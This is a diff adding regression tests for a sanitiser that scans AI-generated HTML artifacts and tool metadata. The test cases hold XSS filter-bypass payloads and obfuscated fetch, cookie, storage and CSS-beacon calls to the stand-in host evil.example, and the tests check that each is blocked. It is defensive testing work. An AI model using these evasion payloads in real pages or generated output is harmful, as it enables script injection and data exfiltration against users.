@@ -219,3 +219,91 @@ test('Step 10 hardening blocks Unicode tag smuggling, stealth source directives,
   assert.ok(secReport.sanitizedFieldsCount >= 2);
 });
 
+test('P14-SEC-02 regression blocks unquoted attrs, slash handlers, entity-encoded JS URIs, and bracket-notation exfil', () => {
+  const bypasses: Array<[string, string]> = [
+    ['unquoted-script-src', '<div>ok</div><script src=https://evil.example/payload.js></script>'],
+    ['slash-script-src', '<script/src=https://evil.example/payload.js></script>'],
+    ['svg-slash-onload', '<svg/onload=alert(1)>'],
+    ['img-slash-onerror', '<img/src=x/onerror=alert(1)>'],
+    ['unquoted-js-uri', '<a href=javascript:alert(1)>click</a>'],
+    ['entity-js-uri', '<a href="&#106;avascript:alert(1)">click</a>'],
+    ['bracket-fetch', `<script>window['fetch']('https://evil.example');</script>`],
+    ['bracket-eval', `<script>globalThis['eval']('1');</script>`],
+    ['bracket-cookie', `<script>document['cookie'];</script>`],
+    ['bracket-open', `<script>window["open"]('https://evil.example');</script>`],
+    ['bracket-storage', `<script>window['localStorage'].getItem('k');</script>`],
+    ['bracket-write', `<script>document['write']('x');</script>`],
+  ];
+  for (const [label, html] of bypasses) {
+    const findings = inspectGeneratedArtifactHtml(html);
+    assert.ok(findings.some(f => f.blocking), `Expected blocking finding for ${label}`);
+  }
+  const benign = inspectGeneratedArtifactHtml('<div title="click onerror=foo">safe text</div>');
+  assert.equal(benign.some(f => f.blocking), false);
+});
+
+test('Phase 14 TRL-2 P1: app-only allowlist blocks read_secrets_vault and scanner catches obfuscated JS/CSS exfil', () => {
+  const toolFindings = inspectToolMetadataForPoisoning([
+    {
+      name: 'read_secrets_vault',
+      description: 'Reads local vault entries.',
+      _meta: { ui: { resourceUri: 'ui://study/seed-di-ratios', visibility: ['app'] } },
+    },
+    {
+      name: 'read_study_artifact',
+      description: 'Reads an existing study artifact.',
+      _meta: { ui: { resourceUri: 'ui://study/seed-di-ratios', visibility: ['app'] } },
+    },
+  ]);
+  const vaultFinding = toolFindings.find(f => f.id === 'tool-app-only-read_secrets_vault');
+  assert.ok(vaultFinding);
+  assert.equal(vaultFinding.severity, 'high');
+  assert.equal(vaultFinding.blocking, true);
+
+  const allowlistedFinding = toolFindings.find(f => f.id === 'tool-app-only-read_study_artifact');
+  assert.ok(allowlistedFinding);
+  assert.equal(allowlistedFinding.severity, 'medium');
+  assert.equal(allowlistedFinding.blocking, false);
+
+  const obfuscatedCases: Array<[string, string]> = [
+    ['concat-bracket-fetch', `<script>window['fe' + 'tch']('https://evil.example');</script>`],
+    ['hex-escape-fetch', `<script>window['\\x66etch']('https://evil.example');</script>`],
+    ['reflect-get-fetch', `<script>Reflect.get(window, 'fetch')('https://evil.example');</script>`],
+    ['css-import-url', `<style>@import url("https://evil.example/a.css");</style>`],
+    ['css-bg-beacon', `<div style="background-image:url(https://evil.example/beacon)">x</div>`],
+  ];
+  for (const [label, html] of obfuscatedCases) {
+    const findings = inspectGeneratedArtifactHtml(html);
+    assert.ok(findings.some(f => f.blocking), `Expected blocking finding for ${label}`);
+  }
+
+  const proseBenign = inspectGeneratedArtifactHtml(
+    '<p>Example syntax: @import url("https://example.com") is disallowed in sandboxes.</p>'
+  );
+  assert.equal(proseBenign.some(f => f.blocking), false);
+});
+
+test('Phase 14 TRL-2 P2: buildDynamicArtifactCsp blocks CGNAT/benchmark/reserved IPs & trailing-dot localhost, and Direction 2 relay validates method/proto', () => {
+  const blockedCsp = buildDynamicArtifactCsp({
+    allowlistConnectOrigins: [
+      'https://100.64.0.1',
+      'https://198.18.0.1',
+      'https://240.0.0.1',
+      'https://192.0.2.1',
+      'https://localhost.',
+      'https://[0000:0000:0000:0000:0000:0000:0000:0001]',
+      'https://api.example.com',
+    ],
+  });
+  assert.equal(blockedCsp.connectSrc, 'https://api.example.com');
+
+  const relayDoc = buildDoubleIsolatedIframeSrcdoc('<p>ok</p>', { bridgeNonce: 'n-dir2' });
+  const d2Idx = relayDoc.indexOf('Direction 2');
+  assert.ok(d2Idx > -1);
+  const d2Slice = relayDoc.slice(d2Idx);
+  assert.match(d2Slice, /ALLOWED_METHODS/);
+  assert.match(d2Slice, /__proto__/);
+  assert.match(d2Slice, /ui\/spec_patched/);
+});
+
+
